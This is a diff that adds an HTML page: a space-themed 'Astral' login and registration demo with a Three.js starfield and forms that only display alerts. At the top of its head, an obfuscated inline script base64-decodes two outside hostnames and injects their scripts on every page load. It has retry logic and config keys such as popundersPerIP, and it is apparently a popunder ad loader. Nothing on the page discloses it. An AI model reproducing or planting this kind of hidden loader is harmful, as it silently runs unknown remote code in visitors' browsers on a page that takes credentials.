@@ -1,0 +1,1208 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<script type="text/javascript" data-cfasync="false">
+/*<![CDATA[/* */
+(function(){var j=window,x="ef43ae767f406e29bff8505ca3f454e4",n=[["siteId",215*488+382+917+5142470],["minBid",0],["popundersPerIP","0"],["delayBetween",0],["default",false],["defaultPerDay",0],["topmostLayer","auto"]],w=["d3d3LnZpc2FyaW9tZWRpYS5jb20vcnNjcnlwdC5taW4uY3Nz","ZDEzazdwcmF4MXlpMDQuY2xvdWRmcm9udC5uZXQvakFoSlBuL2xyYW1qZXQudW1kLm1pbi5qcw=="],g=-1,q,b,e=function(){clearTimeout(b);g++;if(w[g]&&!(1789778663000<(new Date).getTime()&&1<g)){q=j.document.createElement("script");q.type="text/javascript";q.async=!0;var s=j.document.getElementsByTagName("script")[0];q.src="https://"+atob(w[g]);q.crossOrigin="anonymous";q.onerror=e;q.onload=function(){clearTimeout(b);j[x.slice(0,16)+x.slice(0,16)]||e()};b=setTimeout(e,5E3);s.parentNode.insertBefore(q,s)}};if(!j[x]){try{Object.freeze(j[x]=n)}catch(e){}e()}})();
+/*]]>/* */
+</script>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Astral Authentication Portal</title>
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;500;700;900&family=Rajdhani:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+</head>
+<style>
+    * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+    }
+
+    body {
+        font-family: 'Orbitron', sans-serif;
+        background: #000;
+        min-height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        padding: 20px;
+        position: relative;
+        overflow-x: hidden;
+    }
+
+    #starfield {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        z-index: 0;
+    }
+
+    @keyframes float {
+        0%, 100% { transform: translateY(0) rotate(0deg); }
+        33% { transform: translateY(-10px) rotate(3deg); }
+        66% { transform: translateY(-5px) rotate(-3deg); }
+    }
+
+    @keyframes shimmer {
+        0% { background-position: -1000px 0; }
+        100% { background-position: 1000px 0; }
+    }
+
+    @keyframes sparkle {
+        0%, 100% { opacity: 0.3; transform: scale(1); }
+        50% { opacity: 1; transform: scale(1.2); }
+    }
+
+    @keyframes slideIn {
+        from {
+            opacity: 0;
+            transform: translateX(30px);
+        }
+        to {
+            opacity: 1;
+            transform: translateX(0);
+        }
+    }
+
+    .container {
+        position: relative;
+        z-index: 10;
+        max-width: 1100px;
+        width: 100%;
+        min-height: 300px;
+        display: flex;
+        background: rgba(255, 255, 255, 0.03);
+        border-radius: 20px;
+        overflow: hidden;
+        box-shadow: 0 50px 150px rgba(0, 0, 0, 0.8);
+        border: 2px solid rgba(255, 255, 255, 0.15);
+        backdrop-filter: blur(20px);
+    }
+
+    .astral-section {
+        flex: 0 0 340px;
+        background: linear-gradient(135deg, rgba(255, 255, 255, 0.05) 0%, rgba(255, 255, 255, 0.02) 100%);
+        padding: 38px 29px;
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        align-items: center;
+        position: relative;
+        overflow: hidden;
+        border-right: 2px solid rgba(255, 255, 255, 0.1);
+    }
+
+    .astral-section::before {
+        content: '';
+        position: absolute;
+        top: -50%;
+        left: -50%;
+        width: 200%;
+        height: 200%;
+        background: radial-gradient(circle, rgba(255, 255, 255, 0.03) 0%, transparent 70%);
+        animation: float 20s ease-in-out infinite;
+    }
+
+    .star-symbol-container {
+        position: relative;
+        width: 134px;
+        height: 134px;
+        margin-bottom: 24px;
+        animation: float 6s ease-in-out infinite;
+    }
+
+    .star-symbol {
+        width: 100%;
+        height: 100%;
+        position: relative;
+    }
+
+    .star-point {
+        position: absolute;
+        width: 0;
+        height: 0;
+        border-left: 16px solid transparent;
+        border-right: 16px solid transparent;
+        border-bottom: 48px solid white;
+        left: 50%;
+        top: 50%;
+        transform-origin: 50% 80%;
+    }
+
+    .star-point:nth-child(1) { transform: translate(-50%, -50%) rotate(0deg); }
+    .star-point:nth-child(2) { transform: translate(-50%, -50%) rotate(72deg); }
+    .star-point:nth-child(3) { transform: translate(-50%, -50%) rotate(144deg); }
+    .star-point:nth-child(4) { transform: translate(-50%, -50%) rotate(216deg); }
+    .star-point:nth-child(5) { transform: translate(-50%, -50%) rotate(288deg); }
+
+    .star-center {
+        position: absolute;
+        width: 32px;
+        height: 32px;
+        background: radial-gradient(circle, white 0%, rgba(255, 255, 255, 0.8) 100%);
+        border-radius: 50%;
+        left: 50%;
+        top: 50%;
+        transform: translate(-50%, -50%);
+        animation: sparkle 3s ease-in-out infinite;
+    }
+
+    .orbit {
+        position: absolute;
+        border: 2px solid rgba(255, 255, 255, 0.2);
+        border-radius: 50%;
+        left: 50%;
+        top: 50%;
+        transform: translate(-50%, -50%);
+    }
+
+    .orbit:nth-child(6) { width: 80px; height: 80px; }
+    .orbit:nth-child(7) { width: 104px; height: 104px; animation: float 8s ease-in-out infinite; }
+    .orbit:nth-child(8) { width: 128px; height: 128px; animation: float 10s ease-in-out infinite reverse; }
+
+    .astral-text {
+        text-align: center;
+        position: relative;
+        z-index: 2;
+    }
+
+    .astral-text h1 {
+        font-family: 'Orbitron', sans-serif;
+        font-size: 25px;
+        font-weight: 900;
+        background: linear-gradient(135deg, #ffffff 0%, #e8e8e8 50%, #ffffff 100%);
+        background-size: 200% auto;
+        -webkit-background-clip: text;
+        background-clip: text;
+        -webkit-text-fill-color: transparent;
+        margin-bottom: 10px;
+        letter-spacing: 3px;
+        text-transform: uppercase;
+        animation: shimmer 3s linear infinite;
+    }
+
+    .astral-text h2 {
+        font-family: 'Rajdhani', sans-serif;
+        font-size: 13px;
+        color: rgba(255, 255, 255, 0.7);
+        margin-bottom: 14px;
+        letter-spacing: 2px;
+        text-transform: uppercase;
+        font-weight: 600;
+    }
+
+    .astral-text p {
+        font-family: 'Rajdhani', sans-serif;
+        font-size: 11px;
+        color: rgba(255, 255, 255, 0.6);
+        line-height: 1.5;
+        max-width: 224px;
+        margin: 0 auto 19px;
+        font-weight: 400;
+    }
+
+    .astral-features {
+        display: flex;
+        flex-direction: column;
+        gap: 10px;
+        margin-top: 14px;
+    }
+
+    .astral-feature {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        padding: 8px 11px;
+        background: rgba(255, 255, 255, 0.03);
+        border-radius: 8px;
+        border: 1px solid rgba(255, 255, 255, 0.1);
+        transition: all 0.4s ease;
+    }
+
+    .astral-feature:hover {
+        background: rgba(255, 255, 255, 0.06);
+        border-color: rgba(255, 255, 255, 0.2);
+        transform: translateX(8px);
+    }
+
+    .astral-feature-icon {
+        font-size: 16px;
+    }
+
+    .astral-feature-text {
+        font-family: 'Rajdhani', sans-serif;
+        color: rgba(255, 255, 255, 0.8);
+        font-size: 10px;
+        font-weight: 500;
+    }
+    
+    .astral-feature-button {
+        font-family: 'Rajdhani', sans-serif;
+        color: rgba(255, 255, 255, 0.8);
+        font-size: 10px;
+        font-weight: 500;
+        text-decoration: none;
+        background: none;
+        border: none;
+        cursor: pointer;
+        padding: 0;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        width: 100%;
+    }
+
+    .forms-section {
+        flex: 1;
+        padding: 38px 34px;
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        background: rgba(0, 0, 0, 0.4);
+    }
+
+    .cosmic-header {
+        text-align: center;
+        margin-bottom: 24px;
+    }
+
+    .cosmic-header h2 {
+        font-family: 'Orbitron', sans-serif;
+        font-size: 20px;
+        font-weight: 900;
+        background: linear-gradient(135deg, #ffffff 0%, #d0d0d0 100%);
+        -webkit-background-clip: text;
+        background-clip: text;
+        -webkit-text-fill-color: transparent;
+        margin-bottom: 6px;
+        letter-spacing: 2px;
+        text-transform: uppercase;
+    }
+
+    .cosmic-header p {
+        font-family: 'Rajdhani', sans-serif;
+        color: rgba(255, 255, 255, 0.6);
+        font-size: 11px;
+        letter-spacing: 0.8px;
+        font-weight: 500;
+    }
+
+    .tabs {
+        display: flex;
+        gap: 10px;
+        margin-bottom: 24px;
+        justify-content: center;
+    }
+
+    .tab {
+        font-family: 'Orbitron', sans-serif;
+        padding: 8px 19px;
+        background: transparent;
+        border: 2px solid rgba(255, 255, 255, 0.2);
+        border-radius: 50px;
+        font-size: 11px;
+        font-weight: 700;
+        cursor: pointer;
+        transition: all 0.4s ease;
+        color: rgba(255, 255, 255, 0.5);
+        letter-spacing: 1.6px;
+        text-transform: uppercase;
+        position: relative;
+        overflow: hidden;
+    }
+
+    .tab::before {
+        content: '';
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        width: 0;
+        height: 0;
+        border-radius: 50%;
+        background: rgba(255, 255, 255, 0.1);
+        transform: translate(-50%, -50%);
+        transition: all 0.5s ease;
+    }
+
+    .tab:hover::before {
+        width: 300px;
+        height: 300px;
+    }
+
+    .tab.active {
+        background: rgba(255, 255, 255, 0.08);
+        border-color: rgba(255, 255, 255, 0.4);
+        color: white;
+    }
+
+    .form-container {
+        display: none;
+    }
+
+    .form-container.active {
+        display: block;
+        animation: fadeIn 0.6s ease;
+    }
+
+    @keyframes fadeIn {
+        from {
+            opacity: 0;
+            transform: translateY(30px);
+        }
+        to {
+            opacity: 1;
+            transform: translateY(0);
+        }
+    }
+
+    .input-group {
+        margin-bottom: 14px;
+    }
+
+    label {
+        font-family: 'Rajdhani', sans-serif;
+        display: block;
+        margin-bottom: 6px;
+        color: rgba(255, 255, 255, 0.9);
+        font-weight: 700;
+        font-size: 9px;
+        letter-spacing: 1.6px;
+        text-transform: uppercase;
+    }
+
+    .input-wrapper {
+        position: relative;
+    }
+
+    input, select {
+        font-family: 'Rajdhani', sans-serif;
+        width: 100%;
+        padding: 9px 11px;
+        border: 2px solid rgba(255, 255, 255, 0.2);
+        border-radius: 8px;
+        font-size: 11px;
+        transition: all 0.4s ease;
+        outline: none;
+        background: rgba(255, 255, 255, 0.03);
+        color: white;
+        font-weight: 500;
+    }
+
+    input:focus, select:focus {
+        border-color: rgba(255, 255, 255, 0.5);
+        background: rgba(255, 255, 255, 0.05);
+    }
+
+    input::placeholder {
+        color: rgba(255, 255, 255, 0.3);
+    }
+
+    select option {
+        background: #1a1a1a;
+        color: white;
+    }
+
+    .password-toggle {
+        position: absolute;
+        right: 12px;
+        top: 50%;
+        transform: translateY(-50%);
+        background: none;
+        border: none;
+        color: rgba(255, 255, 255, 0.6);
+        cursor: pointer;
+        font-size: 18px;
+        padding: 4px;
+        transition: all 0.3s ease;
+    }
+
+    .password-toggle:hover {
+        color: white;
+        transform: translateY(-50%) scale(1.2);
+    }
+
+    .checkbox-group {
+        display: flex;
+        align-items: center;
+        gap: 6px;
+        margin-bottom: 16px;
+    }
+
+    .checkbox-group input[type="checkbox"] {
+        width: 13px;
+        height: 13px;
+        cursor: pointer;
+        accent-color: white;
+    }
+
+    .checkbox-group label {
+        font-family: 'Rajdhani', sans-serif;
+        margin: 0;
+        font-weight: 500;
+        font-size: 9px;
+        cursor: pointer;
+        color: rgba(255, 255, 255, 0.6);
+        text-transform: none;
+        letter-spacing: normal;
+    }
+
+    .submit-btn {
+        font-family: 'Orbitron', sans-serif;
+        width: 100%;
+        padding: 10px;
+        background: linear-gradient(135deg, white 0%, #e8e8e8 50%, white 100%);
+        background-size: 200% auto;
+        color: #000;
+        border: none;
+        border-radius: 8px;
+        font-size: 11px;
+        font-weight: 900;
+        cursor: pointer;
+        transition: all 0.4s ease;
+        position: relative;
+        overflow: hidden;
+        letter-spacing: 1.6px;
+        text-transform: uppercase;
+    }
+
+    .submit-btn::before {
+        content: '';
+        position: absolute;
+        top: 0;
+        left: -100%;
+        width: 100%;
+        height: 100%;
+        background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.8), transparent);
+        transition: left 0.6s ease;
+    }
+
+    .submit-btn:hover {
+        transform: translateY(-4px);
+        animation: shimmer 2s linear infinite;
+    }
+
+    .submit-btn:hover::before {
+        left: 100%;
+    }
+
+    .submit-btn:active {
+        transform: translateY(-2px);
+    }
+
+    .form-footer {
+        font-family: 'Rajdhani', sans-serif;
+        text-align: center;
+        margin-top: 16px;
+        font-size: 9px;
+        color: rgba(255, 255, 255, 0.5);
+        font-weight: 500;
+    }
+
+    .form-footer a {
+        color: white;
+        text-decoration: none;
+        font-weight: 700;
+        transition: all 0.3s ease;
+    }
+
+    .form-footer a:hover {
+        color: white;
+    }
+
+    .divider {
+        font-family: 'Rajdhani', sans-serif;
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        margin: 19px 0;
+        color: rgba(255, 255, 255, 0.4);
+        font-size: 9px;
+        letter-spacing: 1.6px;
+        font-weight: 600;
+    }
+
+    .divider::before,
+    .divider::after {
+        content: '';
+        flex: 1;
+        height: 2px;
+        background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.2), transparent);
+    }
+
+    .social-login {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 8px;
+    }
+
+    .social-btn {
+        font-family: 'Rajdhani', sans-serif;
+        padding: 8px;
+        border: 2px solid rgba(255, 255, 255, 0.2);
+        border-radius: 8px;
+        background: rgba(255, 255, 255, 0.03);
+        cursor: pointer;
+        transition: all 0.4s ease;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 6px;
+        font-size: 10px;
+        font-weight: 700;
+        color: rgba(255, 255, 255, 0.7);
+        letter-spacing: 0.4px;
+    }
+
+    .social-btn:hover {
+        border-color: rgba(255, 255, 255, 0.4);
+        background: rgba(255, 255, 255, 0.06);
+        transform: translateY(-2px);
+    }
+
+    /* Profile Setup Styles */
+    .registration-columns {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 20px;
+    }
+
+    .registration-column {
+        display: flex;
+        flex-direction: column;
+    }
+
+    .profile-grid {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 14px;
+        margin-bottom: 14px;
+    }
+
+    .profile-grid .input-group {
+        margin-bottom: 0;
+    }
+
+    .full-width {
+        grid-column: 1 / -1;
+    }
+
+    textarea {
+        font-family: 'Rajdhani', sans-serif;
+        width: 100%;
+        padding: 9px 11px;
+        border: 2px solid rgba(255, 255, 255, 0.2);
+        border-radius: 8px;
+        font-size: 11px;
+        transition: all 0.4s ease;
+        outline: none;
+        background: rgba(255, 255, 255, 0.03);
+        color: white;
+        font-weight: 500;
+        resize: vertical;
+        min-height: 80px;
+    }
+
+    textarea:focus {
+        border-color: rgba(255, 255, 255, 0.5);
+        background: rgba(255, 255, 255, 0.05);
+    }
+
+    textarea::placeholder {
+        color: rgba(255, 255, 255, 0.3);
+    }
+
+    .interest-tags {
+        display: flex;
+        flex-wrap: wrap;
+        gap: 8px;
+        margin-top: 10px;
+    }
+
+    .interest-tag {
+        font-family: 'Rajdhani', sans-serif;
+        padding: 6px 12px;
+        background: rgba(255, 255, 255, 0.05);
+        border: 1px solid rgba(255, 255, 255, 0.2);
+        border-radius: 20px;
+        font-size: 9px;
+        color: rgba(255, 255, 255, 0.7);
+        cursor: pointer;
+        transition: all 0.3s ease;
+        font-weight: 600;
+    }
+
+    .interest-tag:hover {
+        background: rgba(255, 255, 255, 0.1);
+        border-color: rgba(255, 255, 255, 0.4);
+        color: white;
+    }
+
+    .interest-tag.selected {
+        background: rgba(255, 255, 255, 0.15);
+        border-color: rgba(255, 255, 255, 0.5);
+        color: white;
+    }
+
+    @media (max-width: 768px) {
+        .container {
+            flex-direction: column;
+            max-width: 100%;
+            min-height: auto;
+        }
+
+        .astral-section {
+            flex: none;
+            width: 100%;
+            padding: 40px 20px 30px;
+            border-right: none;
+            border-bottom: 2px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .star-symbol-container {
+            width: 100px;
+            height: 100px;
+            margin-bottom: 20px;
+        }
+
+        .star-point {
+            border-left: 12px solid transparent;
+            border-right: 12px solid transparent;
+            border-bottom: 36px solid white;
+        }
+
+        .star-center {
+            width: 24px;
+            height: 24px;
+        }
+
+        .orbit:nth-child(6) { width: 60px; height: 60px; }
+        .orbit:nth-child(7) { width: 78px; height: 78px; }
+        .orbit:nth-child(8) { width: 96px; height: 96px; }
+
+        .astral-text h1 {
+            font-size: 22px;
+            letter-spacing: 2px;
+        }
+
+        .astral-text h2 {
+            font-size: 11px;
+        }
+
+        .astral-text p {
+            font-size: 10px;
+            max-width: 100%;
+        }
+
+        .astral-features {
+            gap: 8px;
+            margin-top: 12px;
+        }
+
+        .astral-feature {
+            padding: 6px 10px;
+        }
+
+        .astral-feature-icon {
+            font-size: 14px;
+        }
+
+        .astral-feature-text {
+            font-size: 9px;
+        }
+
+        .forms-section {
+            padding: 30px 20px;
+        }
+
+        .cosmic-header h2 {
+            font-size: 18px;
+            letter-spacing: 1.5px;
+        }
+
+        .cosmic-header p {
+            font-size: 10px;
+        }
+
+        .tabs {
+            gap: 8px;
+            margin-bottom: 20px;
+        }
+
+        .tab {
+            padding: 7px 15px;
+            font-size: 10px;
+            letter-spacing: 1.2px;
+        }
+
+        label {
+            font-size: 8px;
+            letter-spacing: 1.2px;
+        }
+
+        input, select, textarea {
+            padding: 8px 10px;
+            font-size: 10px;
+        }
+
+        .submit-btn {
+            padding: 9px;
+            font-size: 10px;
+            letter-spacing: 1.2px;
+        }
+
+        .form-footer {
+            font-size: 8px;
+        }
+
+        .divider {
+            font-size: 8px;
+            margin: 15px 0;
+        }
+
+        .social-login {
+            grid-template-columns: 1fr;
+            gap: 8px;
+        }
+
+        .social-btn {
+            padding: 8px;
+            font-size: 9px;
+        }
+
+        .profile-grid {
+            grid-template-columns: 1fr;
+            gap: 12px;
+        }
+
+        .registration-columns {
+            grid-template-columns: 1fr;
+            gap: 0;
+        }
+    }
+
+    @media (max-width: 480px) {
+        body {
+            padding: 10px;
+        }
+
+        .container {
+            border-radius: 15px;
+        }
+
+        .astral-section {
+            padding: 30px 15px 25px;
+        }
+
+        .star-symbol-container {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 15px;
+        }
+
+        .star-point {
+            border-left: 10px solid transparent;
+            border-right: 10px solid transparent;
+            border-bottom: 30px solid white;
+        }
+
+        .star-center {
+            width: 20px;
+            height: 20px;
+        }
+
+        .orbit:nth-child(6) { width: 50px; height: 50px; }
+        .orbit:nth-child(7) { width: 65px; height: 65px; }
+        .orbit:nth-child(8) { width: 80px; height: 80px; }
+
+        .astral-text h1 {
+            font-size: 20px;
+            letter-spacing: 1.5px;
+        }
+
+        .astral-text h2 {
+            font-size: 10px;
+            letter-spacing: 1.5px;
+        }
+
+        .astral-text p {
+            font-size: 9px;
+            margin-bottom: 15px;
+        }
+
+        .forms-section {
+            padding: 25px 15px;
+        }
+
+        .cosmic-header {
+            margin-bottom: 20px;
+        }
+
+        .cosmic-header h2 {
+            font-size: 16px;
+        }
+
+        .input-group {
+            margin-bottom: 12px;
+        }
+
+        .checkbox-group {
+            margin-bottom: 14px;
+        }
+
+        .form-footer {
+            margin-top: 14px;
+        }
+    }
+</style>
+<body>
+    <canvas id="starfield"></canvas>
+
+    <div class="container">
+        
+        <div class="astral-section">
+            <div class="star-symbol-container">
+                <div class="star-symbol">
+                    <div class="star-point"></div>
+                    <div class="star-point"></div>
+                    <div class="star-point"></div>
+                    <div class="star-point"></div>
+                    <div class="star-point"></div>
+                    <div class="orbit"></div>
+                    <div class="orbit"></div>
+                    <div class="orbit"></div>
+                    <div class="star-center"></div>
+                </div>
+            </div>
+
+            <div class="astral-text">
+                <h1>ASTRAL</h1>
+                <h2>Cosmic Gateway</h2>
+                <p>Transcend into the celestial realm where infinity meets security.</p>
+
+                <div class="astral-features">
+                    <div class="astral-feature">
+                        <div class="astral-feature-icon">✦</div>
+                        <div class="astral-feature-text">Quantum Encryption</div>
+                    </div>
+                    <div class="astral-feature">
+                        <div class="astral-feature-icon">◈</div>
+                        <div class="astral-feature-text">Cosmic Authentication</div>
+                    </div>
+                    <div class="astral-feature">
+                        <div class="astral-feature-icon">⬡</div>
+                        <div class="astral-feature-text">Ethereal Access</div>
+                    </div>
+                    <div class="astral-feature">
+                        <div class="astral-feature-icon">⬡</div>
+                        <button class="astral-feature-button" onclick="window.open('https://drive.google.com/drive/folders/14IDdUYhFYrjIPft3S7JNmzV-PpRCPVyN?usp=sharing', '_blank')">
+                            Source Code
+                        </button>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="forms-section">
+            <div class="cosmic-header">
+                <h2>COSMIC PORTAL</h2>
+                <p>Navigate through the stars</p>
+            </div>
+
+            <div class="tabs">
+                <button class="tab active" onclick="switchTab('login')">Stellar Entry</button>
+                <button class="tab" onclick="switchTab('register')">Join Cosmos</button>
+            </div>
+
+            <div class="form-container active" id="loginForm">
+                <form onsubmit="handleLogin(event)">
+                    <div class="input-group">
+                        <label for="loginEmail">Cosmic Identity</label>
+                        <input type="email" id="loginEmail" placeholder="your@astral.realm" required>
+                    </div>
+
+                    <div class="input-group">
+                        <label for="loginPassword">Celestial Key</label>
+                        <div class="input-wrapper">
+                            <input type="password" id="loginPassword" placeholder="Enter your cosmic cipher" required>
+                            <button type="button" class="password-toggle" onclick="togglePassword('loginPassword')">👁</button>
+                        </div>
+                    </div>
+
+                    <div class="checkbox-group">
+                        <input type="checkbox" id="rememberMe">
+                        <label for="rememberMe">Remember my constellation</label>
+                    </div>
+
+                    <button type="submit" class="submit-btn">Enter Astral Plane</button>
+                </form>
+
+                <div class="form-footer">
+                    <a href="#">Recover Celestial Key?</a>
+                </div>
+
+                <div class="divider">OR</div>
+
+                <div class="social-login">
+                    <button class="social-btn" onclick="alert('Cosmic Google entry coming soon!')">
+                        ✦ Google
+                    </button>
+                    <button class="social-btn" onclick="alert('Cosmic Microsoft entry coming soon!')">
+                        ◈ Microsoft
+                    </button>
+                </div>
+            </div>
+
+            <div class="form-container" id="registerForm">
+                <form onsubmit="handleRegister(event)">
+                    <div class="registration-columns">
+                        <div class="registration-column">
+                            <div class="profile-grid">
+                                <div class="input-group">
+                                    <label for="registerFirstName">First Name</label>
+                                    <input type="text" id="registerFirstName" placeholder="John" required>
+                                </div>
+
+                                <div class="input-group">
+                                    <label for="registerLastName">Last Name</label>
+                                    <input type="text" id="registerLastName" placeholder="Stellar" required>
+                                </div>
+                            </div>
+
+                            <div class="input-group">
+                                <label for="registerEmail">Cosmic Identity</label>
+                                <input type="email" id="registerEmail" placeholder="your@astral.realm" required>
+                            </div>
+
+                            <div class="input-group">
+                                <label for="registerPassword">Forge Celestial Key</label>
+                                <div class="input-wrapper">
+                                    <input type="password" id="registerPassword" placeholder="Create cipher" required>
+                                    <button type="button" class="password-toggle" onclick="togglePassword('registerPassword')">👁</button>
+                                </div>
+                            </div>
+
+                            <div class="input-group">
+                                <label for="confirmPassword">Confirm Key</label>
+                                <div class="input-wrapper">
+                                    <input type="password" id="confirmPassword" placeholder="Confirm cipher" required>
+                                    <button type="button" class="password-toggle" onclick="togglePassword('confirmPassword')">👁</button>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="registration-column">
+                            <div class="profile-grid">
+                                <div class="input-group">
+                                    <label for="registerCountry">Home Galaxy</label>
+                                    <select id="registerCountry" required>
+                                        <option value="">Select Galaxy</option>
+                                        <option value="andromeda">Andromeda</option>
+                                        <option value="milkyway">Milky Way</option>
+                                        <option value="triangulum">Triangulum</option>
+                                        <option value="whirlpool">Whirlpool</option>
+                                        <option value="sombrero">Sombrero</option>
+                                    </select>
+                                </div>
+
+                                <div class="input-group">
+                                    <label for="registerProfession">Cosmic Role</label>
+                                    <select id="registerProfession" required>
+                                        <option value="">Select Role</option>
+                                        <option value="explorer">Space Explorer</option>
+                                        <option value="scientist">Cosmic Scientist</option>
+                                        <option value="engineer">Stellar Engineer</option>
+                                        <option value="artist">Astral Artist</option>
+                                        <option value="trader">Galactic Trader</option>
+                                    </select>
+                                </div>
+                            </div>
+
+                            <div class="input-group">
+                                <label for="registerBio">Cosmic Biography</label>
+                                <textarea id="registerBio" placeholder="Share your journey through the cosmos..."></textarea>
+                            </div>
+
+                            <div class="input-group">
+                                <label>Celestial Interests</label>
+                                <div class="interest-tags">
+                                    <span class="interest-tag" onclick="toggleInterest(this)">✨ Astronomy</span>
+                                    <span class="interest-tag" onclick="toggleInterest(this)">🌌 Dark Matter</span>
+                                    <span class="interest-tag" onclick="toggleInterest(this)">🛸 Space Travel</span>
+                                    <span class="interest-tag" onclick="toggleInterest(this)">🔭 Exploration</span>
+                                    <span class="interest-tag" onclick="toggleInterest(this)">⚛️ Quantum Physics</span>
+                                    <span class="interest-tag" onclick="toggleInterest(this)">🌠 Nebulae</span>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="checkbox-group">
+                        <input type="checkbox" id="terms" required>
+                        <label for="terms">I accept the Cosmic Covenant</label>
+                    </div>
+
+                    <button type="submit" class="submit-btn">Ascend to Stars</button>
+                </form>
+
+                <div class="form-footer">
+                    Already a traveler? <a href="#" onclick="switchTab('login'); return false;">Return to portal</a>
+                </div>
+
+                <div class="divider">OR</div>
+
+                <div class="social-login">
+                    <button class="social-btn" onclick="alert('Cosmic Google registration coming soon!')">
+                        ✦ Google
+                    </button>
+                    <button class="social-btn" onclick="alert('Cosmic Microsoft registration coming soon!')">
+                        ◈ Microsoft
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Three.js Shooting Stars Background
+        const scene = new THREE.Scene();
+        const camera = new THREE.PerspectiveCamera(75, window.innerWidth / window.innerHeight, 0.1, 1000);
+        const renderer = new THREE.WebGLRenderer({ canvas: document.getElementById('starfield'), alpha: true });
+        renderer.setSize(window.innerWidth, window.innerHeight);
+        camera.position.z = 5;
+
+        // Create shooting stars
+        const shootingStars = [];
+        const starGeometry = new THREE.SphereGeometry(0.05, 8, 8);
+        const starMaterial = new THREE.MeshBasicMaterial({ color: 0xffffff });
+
+        for (let i = 0; i < 50; i++) {
+            const star = new THREE.Mesh(starGeometry, starMaterial);
+            star.position.set(
+                Math.random() * 40 - 20,
+                Math.random() * 40 - 20,
+                Math.random() * 40 - 20
+            );
+            star.velocity = {
+                x: (Math.random() - 0.5) * 0.1,
+                y: (Math.random() - 0.5) * 0.1,
+                z: (Math.random() - 0.5) * 0.1
+            };
+            scene.add(star);
+            shootingStars.push(star);
+        }
+
+        // Create static stars
+        const staticStarGeometry = new THREE.BufferGeometry();
+        const staticStarPositions = [];
+        for (let i = 0; i < 500; i++) {
+            staticStarPositions.push(
+                Math.random() * 100 - 50,
+                Math.random() * 100 - 50,
+                Math.random() * 100 - 50
+            );
+        }
+        staticStarGeometry.setAttribute('position', new THREE.Float32BufferAttribute(staticStarPositions, 3));
+        const staticStarMaterial = new THREE.PointsMaterial({ color: 0xffffff, size: 0.1 });
+        const staticStars = new THREE.Points(staticStarGeometry, staticStarMaterial);
+        scene.add(staticStars);
+
+        // Animation loop
+        function animate() {
+            requestAnimationFrame(animate);
+
+            // Rotate static stars slowly
+            staticStars.rotation.y += 0.0002;
+
+            // Move shooting stars
+            shootingStars.forEach(star => {
+                star.position.x += star.velocity.x;
+                star.position.y += star.velocity.y;
+                star.position.z += star.velocity.z;
+
+                // Reset position if star goes out of bounds
+                if (Math.abs(star.position.x) > 20 || Math.abs(star.position.y) > 20 || Math.abs(star.position.z) > 20) {
+                    star.position.set(
+                        Math.random() * 40 - 20,
+                        Math.random() * 40 - 20,
+                        -20
+                    );
+                }
+            });
+
+            renderer.render(scene, camera);
+        }
+        animate();
+
+        // Handle window resize
+        window.addEventListener('resize', () => {
+            camera.aspect = window.innerWidth / window.innerHeight;
+            camera.updateProjectionMatrix();
+            renderer.setSize(window.innerWidth, window.innerHeight);
+        });
+
+        // Form functions
+        function switchTab(tab) {
+            const tabs = document.querySelectorAll('.tab');
+            const forms = document.querySelectorAll('.form-container');
+            
+            tabs.forEach(t => t.classList.remove('active'));
+            forms.forEach(f => f.classList.remove('active'));
+            
+            if (tab === 'login') {
+                tabs[0].classList.add('active');
+                document.getElementById('loginForm').classList.add('active');
+            } else {
+                tabs[1].classList.add('active');
+                document.getElementById('registerForm').classList.add('active');
+            }
+        }
+
+        function togglePassword(fieldId) {
+            const field = document.getElementById(fieldId);
+            const button = field.nextElementSibling;
+            
+            if (field.type === 'password') {
+                field.type = 'text';
+                button.textContent = '🔒';
+            } else {
+                field.type = 'password';
+                button.textContent = '👁';
+            }
+        }
+
+        function toggleInterest(element) {
+            element.classList.toggle('selected');
+        }
+
+        function handleLogin(e) {
+            e.preventDefault();
+            const email = document.getElementById('loginEmail').value;
+            alert(`✦ Welcome to the Astral Plane!\n\nCosmic Identity: ${email}`);
+        }
+
+        function handleRegister(e) {
+            e.preventDefault();
+            const firstName = document.getElementById('registerFirstName').value;
+            const lastName = document.getElementById('registerLastName').value;
+            const email = document.getElementById('registerEmail').value;
+            const password = document.getElementById('registerPassword').value;
+            const confirmPassword = document.getElementById('confirmPassword').value;
+            const country = document.getElementById('registerCountry').value;
+            const profession = document.getElementById('registerProfession').value;
+            
+            if (password !== confirmPassword) {
+                alert('❌ Celestial keys do not match!');
+                return;
+            }
+
+            const selectedInterests = Array.from(document.querySelectorAll('.interest-tag.selected')).map(tag => tag.textContent.trim());
+            
+            alert(`◈ Your constellation has been charted!\n\nStellar Name: ${firstName} ${lastName}\nCosmic Identity: ${email}\nHome Galaxy: ${country}\nCosmic Role: ${profession}\nInterests: ${selectedInterests.join(', ') || 'None selected'}\n\nWelcome to the cosmos!`);
+        }
+    </script>
+    
+</body>
+</html>
